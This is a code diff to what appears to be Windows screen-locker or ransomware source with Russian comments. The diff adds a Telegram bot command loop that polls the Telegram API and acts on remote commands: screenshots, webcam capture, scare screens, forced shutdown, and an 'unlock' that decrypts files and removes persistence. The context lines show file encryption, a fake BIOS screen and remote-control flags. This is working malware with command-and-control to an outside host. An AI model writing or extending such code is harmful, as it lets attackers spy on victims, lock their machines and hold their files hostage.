@@ -44,12 +44,13 @@ static std::string g_input;
 static bool g_unlocked = false;
 static HWND g_hwnd = nullptr;
 static bool g_running = true;
-static int g_delay_seconds = 300; // 5 МИНУТ ОЖИДАНИЯ
+static int g_delay_seconds = 300; // 5 МИНУТ
 static bool g_input_enabled = false;
 static RECT g_btn_rect = {0, 0, 0, 0};
 static bool g_decrypting = false;
 static int g_decrypt_progress = 0;
 static bool g_rce_active = true;
+static bool g_awaiting_text = false;
 static std::wstring g_overlay_text = L"";
 
 static std::wstring g_username = L"Unknown";
@@ -391,6 +392,49 @@ void SpawnStorm() {
     std::uniform_int_distribution<> disY(0, GetSystemMetrics(SM_CYSCREEN) - 50);
     for (int i = 0; i < 20; i++) { CreateWindowExW(WS_EX_TOPMOST | WS_EX_TOOLWINDOW, SPAM_CLASS, L"Error", WS_POPUP | WS_VISIBLE, disX(gen), disY(gen), 150, 50, nullptr, nullptr, GetModuleHandle(nullptr), nullptr); }
 }
+
+// --- ИСПРАВЛЕННЫЙ TELEGRAM LOOP ---
+void TelegramLoop() {
+    HINTERNET hInternet = InternetOpenW(L"Bot", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
+    if (!hInternet) return;
+    
+    std::wstring flushUrl = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/getUpdates?offset=-1";
+    HINTERNET hFlush = InternetOpenUrlW(hInternet, flushUrl.c_str(), NULL, 0, INTERNET_FLAG_RELOAD, 0);
+    if (hFlush) InternetCloseHandle(hFlush);
+
+    std::wstring getUpdatesUrl = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/getUpdates?timeout=30";
+    
+    while (g_rce_active) {
+        HINTERNET hConnect = InternetOpenUrlW(hInternet, getUpdatesUrl.c_str(), NULL, 0, INTERNET_FLAG_RELOAD, 0);
+        if (hConnect) {
+            char buf[8192]; DWORD read = 0; std::string response;
+            while (InternetReadFile(hConnect, buf, sizeof(buf) - 1, &read) && read > 0) { buf[read] = 0; response += buf; }
+            InternetCloseHandle(hConnect);
+
+            size_t cbPos = response.find("\"data\":\"");
+            if (cbPos != std::string::npos) {
+                cbPos += 8; size_t endPos = response.find("\"", cbPos);
+                if (endPos != std::string::npos) {
+                    std::string cmd = response.substr(cbPos, endPos - cbPos);
+                    if (cmd == "screen") { SendScreenshot(); }
+                    else if (cmd == "webcam") { CaptureWebcamPowerShell(); SendTelegramMessage(L"Попытка снимка...", true); }
+                    else if (cmd == "text") { g_awaiting_text = true; SendTelegramMessage(L"Напиши текст:"); }
+                    else if (cmd == "sound") { PlaySoundW(L"SystemStart", NULL, SND_ALIAS | SND_ASYNC); SendTelegramMessage(L"Звук включен.", true); }
+                    else if (cmd == "screamer") { ShowScreamer(); SendTelegramMessage(L"Скример показан.", true); }
+                    else if (cmd == "unlock") { 
+                        DecryptAllRoots(); RemovePersistence(); StopMusic(); 
+                        HWND hBios = FindWindowW(BIOS_FAKE_CLASS, nullptr); if (hBios) DestroyWindow(hBios);
+                        g_unlocked = true; g_rce_active = false; PostMessageW(g_hwnd, WM_CLOSE, 0, 0); SendTelegramMessage(L"ПК разблокирован."); 
+                    }
+                    else if (cmd == "shutdown") { SendTelegramMessage(L"Выключение..."); system("shutdown /s /t 0"); }
+                }
+            }
+        }
+        Sleep(1000);
+    }
+    InternetCloseHandle(hInternet);
+}
+
 
 // --- ГЛАВНОЕ ОКНО ---
 static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
